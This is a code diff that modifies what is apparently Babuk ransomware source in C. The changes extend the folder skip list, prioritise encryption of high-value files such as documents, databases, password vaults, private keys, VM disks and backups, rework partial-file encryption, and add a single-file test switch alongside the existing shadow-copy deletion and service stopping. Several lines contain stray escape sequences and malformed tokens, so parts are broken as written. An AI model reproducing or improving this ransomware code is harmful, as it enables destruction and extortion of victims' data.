@@ -30,7 +30,7 @@
 #define NOTE_FILE_NAME L"HOW_TO_RECOVER_FILES.txt"
 
 static const WCHAR* black[] = {
-    0, L"AppData", L"Boot", L"Windows", L"Windows.old",
+    0, L"AppData", L"Boot", L"Windows", L"Windows.old", L"System Volume Information", L"$WinREAgent", L"Recovery", L"PerfLogs", L"Config.Msi", L"MSOCache", L"OneDriveTemp", L"pagefile.sys", L"hiberfil.sys", L"swapfile.sys", L"DumpStack.log.tmp",
     L"Tor Browser", L"Internet Explorer", L"Google", L"Opera",
     L"Opera Software", L"Mozilla", L"Mozilla Firefox", L"$Recycle.Bin",
     L"ProgramData", L"All Users", L"autorun.inf", L"boot.ini", L"bootfont.bin",
@@ -108,7 +108,7 @@ static const CHAR ransom_note[] =
 "xxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxx"
 ;
 
-static QUEUE que_f;
+static QUEUE que_f;`nstatic QUEUE que_h;
 static QUEUE que_p;
 static BOOL debug_mode = 0;
 
@@ -124,6 +124,20 @@ static HCRYPTPROV hProv = 0;
 
 #define CONST_LARGE_FILE 0x1400000
 #define CONST_MEDIUM_FILE 0x500000
+#define CONST_CHUNK 0x400000
+#define CONST_BLOCKS 3
+
+static const WCHAR* high_value[] = { L.doc, L.docx, L.xls, L.xlsx, L.ppt, L.pptx, L.pdf, L.odt, L.rtf, L.txt, L.csv, L.sql, L.mdb, L.accdb, L.pst, L.ost, L.eml, L.msg, L.kdbx, L.key, L.pfx, L.psd, L.ai, L.indd, L.dwg, L.dxf, L.jpg, L.jpeg, L.png, L.tif, L.raw, L.cr2, L.nef, L.mp4, L.mov, L.zip, L.rar, L.7z, L.bak, L.vhdx, L.vmdk, L.qcow2, L.iso };
+
+static BOOL is_high_value(LPCWSTR name) {
+    for (int i = lstrlenW(name) - 1; i >= 0; i--) {
+        if (name[i] == L.) {
+            for (DWORD h = 0; h < _countof(high_value); h++) if (!lstrcmpiW(name + i, high_value[h])) return TRUE;
+            return FALSE;
+        }
+    }
+    return FALSE;
+}
 
 struct BABUK_KEYS {
     BYTE               hc256_key[32];
@@ -171,13 +185,13 @@ void _encrypt_file(WCHAR* filePath) {
         if (MoveFileExW(filePath, newName, MOVEFILE_WRITE_THROUGH | MOVEFILE_REPLACE_EXISTING) != 0) {
         retry:;
             HANDLE hFile = CreateFileW(newName, GENERIC_READ | GENERIC_WRITE, 0, 0, OPEN_EXISTING, FILE_FLAG_SEQUENTIAL_SCAN, 0);
-            _hfree(newName);
+            /* newName stays allocated for the retry path */
 
             DWORD dwRead;
-            DWORD dwWrite;
+            DWORD dwWrite; BOOL writeOk = TRUE;
             if (hFile != INVALID_HANDLE_VALUE) {
                 GetFileSizeEx(hFile, &fileSize);
-                if (BYTE* ioBuffer = (BYTE*)_halloc(CONST_BLOCK_PLUS)) {
+                if (BYTE* ioBuffer = (BYTE*)_halloc(CONST_CHUNK)) {
                     CryptGenRandom(hProv, 32, babuk_session.curve25519_private);
                     babuk_session.curve25519_private[0] &= 248;
                     babuk_session.curve25519_private[31] &= 127;
@@ -196,45 +210,38 @@ void _encrypt_file(WCHAR* filePath) {
 
                     fileOffset.QuadPart = 0;
                     SetFilePointerEx(hFile, fileOffset, 0, FILE_BEGIN);
-                    if (fileSize.QuadPart > CONST_LARGE_FILE) {
-                        fileChunks.QuadPart = fileSize.QuadPart / 0xA00000i64;
-                        for (LONGLONG i = 0; i < fileChunks.QuadPart; i++) {
-                            ReadFile(hFile, ioBuffer, CONST_BLOCK_PLUS, &dwRead, 0);
+                    if (fileSize.QuadPart <= (LONGLONG)CONST_CHUNK * CONST_BLOCKS) {
+                        LONGLONG left = fileSize.QuadPart;
+                        while (left > 0) {
+                            DWORD want = (DWORD)(left > CONST_CHUNK ? CONST_CHUNK : left);
+                            if (!ReadFile(hFile, ioBuffer, want, &dwRead, 0) || dwRead != want) { writeOk = FALSE; break; }
                             ECRYPT_process_bytes(0, &ctx, ioBuffer, ioBuffer, dwRead);
                             SetFilePointerEx(hFile, fileOffset, 0, FILE_BEGIN);
-                            WriteFile(hFile, ioBuffer, CONST_BLOCK_PLUS, &dwWrite, 0);
-
-                            fileOffset.QuadPart += 0xA00000i64;
-                            SetFilePointerEx(hFile, fileOffset, 0, FILE_BEGIN);
+                            if (!WriteFile(hFile, ioBuffer, dwRead, &dwWrite, 0) || dwWrite != dwRead) { writeOk = FALSE; break; }
+                            fileOffset.QuadPart += dwRead;
+                            left -= dwRead;
                         }
                     }
-                    else if (fileSize.QuadPart > CONST_MEDIUM_FILE) {
-                        LONGLONG jump = fileSize.QuadPart / 3;
-
-                        for (LONGLONG i = 0; i < 3; i++) {
-                            ReadFile(hFile, ioBuffer, CONST_BLOCK_PLUS, &dwRead, 0);
+                    else {
+                        LONGLONG blockOff[CONST_BLOCKS];
+                        blockOff[0] = 0;
+                        blockOff[1] = (fileSize.QuadPart / 2) - (CONST_CHUNK / 2);
+                        blockOff[2] = fileSize.QuadPart - CONST_CHUNK;
+                        for (int b = 0; b < CONST_BLOCKS; b++) {
+                            fileOffset.QuadPart = blockOff[b];
+                            SetFilePointerEx(hFile, fileOffset, 0, FILE_BEGIN);
+                            if (!ReadFile(hFile, ioBuffer, CONST_CHUNK, &dwRead, 0) || dwRead != CONST_CHUNK) { writeOk = FALSE; break; }
                             ECRYPT_process_bytes(0, &ctx, ioBuffer, ioBuffer, dwRead);
                             SetFilePointerEx(hFile, fileOffset, 0, FILE_BEGIN);
-                            WriteFile(hFile, ioBuffer, dwRead, &dwWrite, 0);
-
-                            fileOffset.QuadPart += jump;
-                            SetFilePointerEx(hFile, fileOffset, 0, FILE_BEGIN);
+                            if (!WriteFile(hFile, ioBuffer, dwRead, &dwWrite, 0) || dwWrite != dwRead) { writeOk = FALSE; break; }
                         }
-                    }
-                    else if (fileSize.QuadPart > 0) {
-                        LONGLONG block_size = fileSize.QuadPart > 64 ? fileSize.QuadPart / 10 : fileSize.QuadPart;
-
-                        ReadFile(hFile, ioBuffer, block_size, &dwRead, 0);
-                        ECRYPT_process_bytes(0, &ctx, ioBuffer, ioBuffer, dwRead);
-                        SetFilePointerEx(hFile, fileOffset, 0, FILE_BEGIN);
-                        WriteFile(hFile, ioBuffer, dwRead, &dwWrite, 0);
                     }
 
                     _memset((BYTE*)&ctx, 0, sizeof(ECRYPT_ctx));
 
                     fileOffset.QuadPart = 0;
                     SetFilePointerEx(hFile, fileOffset, 0, FILE_END);
-                    WriteFile(hFile, (BYTE*)&babuk_meta, sizeof(BABUK_FILEMETA), &dwWrite, 0);
+                    if (writeOk) WriteFile(hFile, (BYTE*)&babuk_meta, sizeof(BABUK_FILEMETA), &dwWrite, 0);
 
                     _hfree(ioBuffer);
                 }
@@ -355,7 +362,7 @@ void find_files_recursive(LPCWSTR dirPath)
             do
             {
                 for (DWORD i = 0; i < _countof(black); ++i) {
-                    if (!lstrcmpiW(fd.cFileName, black[i])) {
+                    if (black[i] && !lstrcmpiW(fd.cFileName, black[i])) {
                         goto skip;
                     }
                 }
@@ -371,7 +378,7 @@ void find_files_recursive(LPCWSTR dirPath)
                             if (
                                 lstrcmpiW(fd.cFileName + i, L".exe") == 0
                                 ||
-                                lstrcmpiW(fd.cFileName + i, L".dll") == 0
+                                lstrcmpiW(fd.cFileName + i, L".dll") == 0`r`n                                ||`r`n                                lstrcmpiW(fd.cFileName + i, L".sys") == 0`r`n                                ||`r`n                                lstrcmpiW(fd.cFileName + i, L".mui") == 0
                                 ||
                                 lstrcmpiW(fd.cFileName + i, RANSOM_EXT) == 0
                                 ) {
@@ -381,8 +388,13 @@ void find_files_recursive(LPCWSTR dirPath)
                         }
                     }
 
-                    while (_que_push(&que_f, localDir, FALSE) == 0) {
+                    QUEUE* q = is_high_value(fd.cFileName) ? &que_h : &que_f;
+                    while (_que_push(q, localDir, FALSE) == 0) {
                         INT iError = 0;
+                        while (WCHAR* path = _que_pop(&que_h, FALSE, &iError)) {
+                            _encrypt_file(path);
+                            _hfree(path);
+                        }
                         while (WCHAR* path = _que_pop(&que_f, FALSE, &iError)) {
                             _encrypt_file(path);
                             _hfree(path);
@@ -432,7 +444,7 @@ void find_paths_recursive(LPWSTR dirPath)
                 if (fd.dwFileAttributes & FILE_ATTRIBUTE_DIRECTORY)
                 {
                     for (DWORD i = 0; i < _countof(black); ++i) {
-                        if (!lstrcmpiW(fd.cFileName, black[i])) {
+                        if (black[i] && !lstrcmpiW(fd.cFileName, black[i])) {
                             goto skip;
                         }
                     }
@@ -477,6 +489,10 @@ DWORD WINAPI lilBabuk(LPVOID lpData) {
         }
     }
     else {
+        while ((path = _que_pop(&que_h, TRUE, &iError)) != 0) {
+            _encrypt_file(path);
+            _hfree(path);
+        }
         while ((path = _que_pop(&que_f, TRUE, &iError)) != 0) {
             _encrypt_file(path);
             _hfree(path);
@@ -578,13 +594,13 @@ void entry() {
         SetProcessShutdownParameters(0, 0);
 
         if (WCHAR* logFile = argz_value(argc, argv, L"debug")) {
-            black[0] = logFile;
+            { WCHAR* bs = logFile; for (WCHAR* bq = logFile; *bq; bq++) if (*bq == L'\\') bs = bq + 1; black[0] = bs; }
 
             _dbg_initialize(logFile);
             debug_mode = 1;
         }
 
-        _stop_services();
+        if (WCHAR* tf = argz_value(argc, argv, L"testfile")) { _encrypt_file(tf); ExitProcess(0); } _stop_services();
         _stop_processes();
         _remove_shadows();
 
@@ -597,7 +613,7 @@ void entry() {
         DWORD dwNumberOfThreads = dwNumberOfProcessors * 4;
         DWORD dwNumberOfThreadsDivideBy2 = dwNumberOfThreads / 2;
 
-        _que_initialize(&que_f, dwNumberOfThreads * 6);
+        _que_initialize(&que_f, dwNumberOfThreads * 6);`r`n        _que_initialize(&que_h, dwNumberOfThreads * 6);
         _que_initialize(&que_p, dwNumberOfThreadsDivideBy2 * 3);
 
         HANDLE* hP_Threads = (HANDLE*)_halloc(dwNumberOfThreadsDivideBy2 * sizeof(HANDLE));
@@ -693,6 +709,9 @@ void entry() {
             }
             WaitForMultipleObjects(dwNumberOfThreadsDivideBy2, hP_Threads, TRUE, INFINITE);
 
+            for (int i = 0; i < dwNumberOfThreadsDivideBy2; i++) {
+                _que_push(&que_h, 0, TRUE);
+            }
             for (int i = 0; i < dwNumberOfThreadsDivideBy2; i++) {
                 _que_push(&que_f, 0, TRUE);
             }
